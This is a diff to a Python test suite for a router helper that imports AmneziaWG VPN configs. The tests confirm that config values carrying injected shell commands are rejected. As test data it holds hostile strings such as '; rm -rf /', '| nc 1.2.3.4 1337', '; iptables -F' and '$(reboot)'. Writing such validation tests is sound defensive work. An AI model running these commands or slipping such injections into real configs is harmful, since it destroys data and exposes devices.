@@ -682,24 +682,71 @@ class HelperTests(unittest.TestCase):
         self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
 
         p5 = self.config(extra='PostUp = iptables -I INPUT -p tcp --dport 22 -j ACCEPT\n')
-        self.run_helper('apply-key', 'awg0', str(p5), ok=False)
+        res5 = self.run_helper('apply-key', 'awg0', str(p5), ok=False)
+        self.assertIn("forbidden command directive: PostUp", res5.stderr)
         self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
 
-        p6 = self.config(extra='PreUp = /bin/sh -c reboot\n')
-        self.run_helper('apply-key', 'awg0', str(p6), ok=False)
+        p6 = self.config(extra='pre_down = /bin/sh -c reboot\n')
+        res6 = self.run_helper('apply-key', 'awg0', str(p6), ok=False)
+        self.assertIn("forbidden command directive: pre_down", res6.stderr)
         self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
 
         p7 = self.config(extra='# $(reboot)\n')
         self.run_helper('apply-key', 'awg0', str(p7), ok=False)
         self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
 
-        p8 = self.config(extra='I1 = <r 2>; iptables -F\n')
-        self.run_helper('apply-key', 'awg0', str(p8), ok=False)
+        # Single I1 test verifying rejection is strictly from ';' / invalid format
+        p_i1 = self.router / 'secrets' / 'single_i1_cmd.conf'
+        p_i1.write_text(
+            "PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\n"
+            "PublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\n"
+            "Address = 10.0.0.2/32\n"
+            "Jc = 4\n"
+            "Endpoint = vpn.example:443\n"
+            "I1 = <r 2>; iptables -F\n"
+        )
+        res_i1 = self.run_helper('apply-key', 'awg0', str(p_i1), ok=False)
+        self.assertIn("invalid format for I1", res_i1.stderr)
         self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        # Single I2–I5 tests verifying each init packet format is validated and commands are rejected
+        for idx, evil_val in enumerate([
+            "<rd 4> && reboot",
+            "<rc 8> | nc 1.2.3.4 1337",
+            "<t>; rm -rf /",
+            "<b 0x1234> ; uci set firewall.test=1",
+        ], start=2):
+            p_i = self.router / 'secrets' / f'single_i{idx}_cmd.conf'
+            p_i.write_text(
+                "PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\n"
+                "PublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\n"
+                "Address = 10.0.0.2/32\n"
+                "Jc = 4\n"
+                "Endpoint = vpn.example:443\n"
+                f"I{idx} = {evil_val}\n"
+            )
+            res_i = self.run_helper('apply-key', 'awg0', str(p_i), ok=False)
+            self.assertIn(f"invalid format for I{idx}", res_i.stderr)
+            self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
 
         p9 = self.config(extra='I1 = <r 2>$(reboot)\n')
         self.run_helper('apply-key', 'awg0', str(p9), ok=False)
         self.assertEqual(json.loads((self.root / 'uci.json').read_text()), {})
+
+        # Keys with benign prefixes (e.g. ScriptTimeout, CommandOption, PostUpdate) must NOT be rejected
+        p_benign = self.router / 'secrets' / 'benign_directive_prefixes.conf'
+        p_benign.write_text(
+            "PrivateKey = aGVsbG9wcml2YXRla2V5MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM=\n"
+            "PublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\n"
+            "Address = 10.0.0.2/32\n"
+            "Jc = 4\n"
+            "Endpoint = vpn.example:443\n"
+            "ScriptTimeout = 30\n"
+            "CommandOption = fast\n"
+            "PostUpdate = off\n"
+        )
+        res_benign = self.run_helper('apply-key', 'awg0', str(p_benign))
+        self.assertIn('address=10.0.0.2/32', res_benign.stdout)
 
     def test_amnezia_wg_2_random_bytes_init_packet_accepted(self):
         awg2_conf = (
@@ -725,6 +772,10 @@ class HelperTests(unittest.TestCase):
             "MaxHandshakeAttempts = 15-20\n"
             "ContentPaddingAddition = 10-100\n"
             "I1 = <r 2><b 0x818000010001000000000354526b044d61696c0272550000010001c00c000100010000001e00045fa32938>\n"
+            "I2 = <rd 4>\n"
+            "I3 = <rc 8>\n"
+            "I4 = <t>\n"
+            "I5 = <b 0xabcd>\n"
             "\n"
             "[Peer]\n"
             "PublicKey = aGVsbG9wdWJsaWNrZXkxMjM0NTY3ODkwMTIzNDU2Nzg5MDEyMzQ=\n"
@@ -742,6 +793,10 @@ class HelperTests(unittest.TestCase):
         self.assertEqual(data.get('network.awg0.awg_s3'), '943')
         self.assertEqual(data.get('network.awg0.awg_s4'), '12')
         self.assertEqual(data.get('network.awg0.awg_i1'), '<r 2><b 0x818000010001000000000354526b044d61696c0272550000010001c00c000100010000001e00045fa32938>')
+        self.assertEqual(data.get('network.awg0.awg_i2'), '<rd 4>')
+        self.assertEqual(data.get('network.awg0.awg_i3'), '<rc 8>')
+        self.assertEqual(data.get('network.awg0.awg_i4'), '<t>')
+        self.assertEqual(data.get('network.awg0.awg_i5'), '<b 0xabcd>')
         self.assertEqual(data.get('network.awg0.awg_rekey_after_time'), '100-120')
         self.assertEqual(data.get('network.awg0_peer.persistent_keepalive'), '25-35')
 
